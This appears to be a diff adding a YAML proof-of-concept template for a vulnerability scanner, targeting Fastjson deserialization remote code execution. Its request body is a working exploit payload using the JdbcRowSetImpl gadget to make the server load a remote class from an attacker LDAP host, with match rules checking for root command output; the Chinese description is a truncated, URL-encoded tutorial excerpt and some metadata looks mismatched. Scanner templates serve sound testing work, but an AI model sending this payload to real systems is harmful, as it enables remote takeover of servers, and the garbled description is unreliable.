@@ -1,0 +1,125 @@
+Id:
+VulnIde: 'vuln-Tss-6339'
+Name: '框架安全之 Fastjson 渗透'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/fastjson'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:78.0) Gecko/20100101 Firefox/78.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+      Content-Type: application/json
+    PostData: |-
+      {
+      "@type":"com.sun.rowset.JdbcRowSetImpl",
+      "dataSourceName":"ldap://192.168.112.146:9999/evilclass",
+      "autoCommit":true
+      }
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】框架安全之 Fastjson 渗透
+  
+  【复现要点（语料节选）】
+  %3Cblockquote%3E
+  %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/4T52S_yzIo4uYSKkLhtudQ"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  %3Cblockquote%3E
+  %3Cp%3E本篇文章是 Fastjson 框架漏洞复现，记录了近几年来爆出的 Fastjson 框架漏洞，主要分为四个部分：Fastjson 简介、Fastjson 环境搭建、Fastjson 漏洞复现、Fastjson 工具介绍。%3C/p%3E
+  %3C/blockquote%3E
+  %3Cp%3E本篇文章由浅入深地介绍了 Fastjson 的一系列反序列化漏洞，基于 RMI 或 LDAP 方式反序列化漏洞利用对 Fastjson 进行 RCE。在学习 Fastjson 过程中阅读了几十篇中英文 Fastjson 相关技术文章，最终按照作者我的思路进行总结，相关参考文章也在文末列出。此外，文中可能会出现部分错误，望读者指出，谢谢。接着，开始我们的 Fastjson 框架渗透学习！！%3C/p%3E
+  %3Ch2%3E一、Fastjson 简介%3C/h2%3E
+  %3Cp%3EFastjson是Java语言编写的高性能开源JSON解析库，由阿里巴巴开发，用于将Java对象转化为JSON格式字符串，也可以将JSON格式字符串转化为等价的Java对象，Fastjson可以处理任意Java对象，包括没有源代码的已存在对象。具有以下几个特点：%3C/p%3E
+  %3Cblockquote%3E
+  %3Cp%3E速度快%3C/p%3E
+  %3Cp%3E广泛使用%3C/p%3E
+  %3Cp%3E测试完备%3C/p%3E
+  %3Cp%3E使用简单%3C/p%3E
+  %3Cp%3E功能完备%3C/p%3E
+  %3C/blockquote%3E
+  %3Ch3%3EJNDI%3C/h3%3E
+  %3Cp%3EJNDI (Java Naming and Directory Interface)是一组%3Cstrong%3E应用程序接口%3C/strong%3E，提供了%3Cstrong%3E查找和访问%3C/strong%3E命名和目录服务的通用、统一的接口，用于定位网络、用户、对象和服务等资源，是J2EE规范中是重要的规范之一。（可以理解为JNDI在J2EE中是一台交换机，将组件、资源、服务取了名字，再通过名字来查找）%3C/p%3E
+  %3Cp%3EJNDI底层支持RMI远程对象，JNDI接口可以访问和调用RMI注册过的服务。%3C/p%3E
+  %
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12568）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112568
+  https://mp.weixin.qq.com/s/4T52S_yzIo4uYSKkLhtudQ
+  http://www.joaomatosf.com/rnp/java_files/jdk-8u20-linux-x64.tar.gz
+  https://github.com/mbechler/marshalsec
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 框架安全之 Fastjson 渗透
+    Description: |
+      【语料描述】框架安全之 Fastjson 渗透
+      
+      【复现要点（语料节选）】
+      %3Cblockquote%3E
+      %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/4T52S_yzIo4uYSKkLhtudQ"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      %3Cblockquote%3E
+      %3Cp%3E本篇文章是 Fastjson 框架漏洞复现，记录了近几年来爆出的 Fastjson 框架漏洞，主要分为四个部分：Fastjson 简介、Fastjson 环境搭建、Fastjson 漏洞复现、Fastjson 工具介绍。%3C/p%3E
+      %3C/blockquote%3E
+      %3Cp%3E本篇文章由浅入深地介绍了 Fastjson 的一系列反序列化漏洞，基于 RMI 或 LDAP 方式反序列化漏洞利用对 Fastjson 进行 RCE。在学习 Fastjson 过程中阅读了几十篇中英文 Fastjson 相关技术文章，最终按照作者我的思路进行总结，相关参考文章也在文末列出。此外，文中可能会出现部分错误，望读者指出，谢谢。接着，开始我们的 Fastjson 框架渗透学习！！%3C/p%3E
+      %3Ch2%3E一、Fastjson 简介%3C/h2%3E
+      %3Cp%3EFastjson是Java语言编写的高性能开源JSON解析库，由阿里巴巴开发，用于将Java对象转化为JSON格式字符串，也可以将JSON格式字符串转化为等价的Java对象，Fastjson可以处理任意Java对象，包括没有源代码的已存在对象。具有以下几个特点：%3C/p%3E
+      %3Cblockquote%3E
+      %3Cp%3E速度快%3C/p%3E
+      %3Cp%3E广泛使用%3C/p%3E
+      %3Cp%3E测试完备%3C/p%3E
+      %3Cp%3E使用简单%3C/p%3E
+      %3Cp%3E功能完备%3C/p%3E
+      %3C/blockquote%3E
+      %3Ch3%3EJNDI%3C/h3%3E
+      %3Cp%3EJNDI (Java Naming and Directory Interface)是一组%3Cstrong%3E应用程序接口%3C/strong%3E，提供了%3Cstrong%3E查找和访问%3C/strong%3E命名和目录服务的通用、统一的接口，用于定位网络、用户、对象和服务等资源，是J2EE规范中是重要的规范之一。（可以理解为JNDI在J2EE中是一台交换机，将组件、资源、服务取了名字，再通过名字来查找）%3C/p%3E
+      %3Cp%3EJNDI底层支持RMI远程对象，JNDI接口可以访问和调用RMI注册过的服务。%3C/p%3E
+      %
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12568）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12568)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12568). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
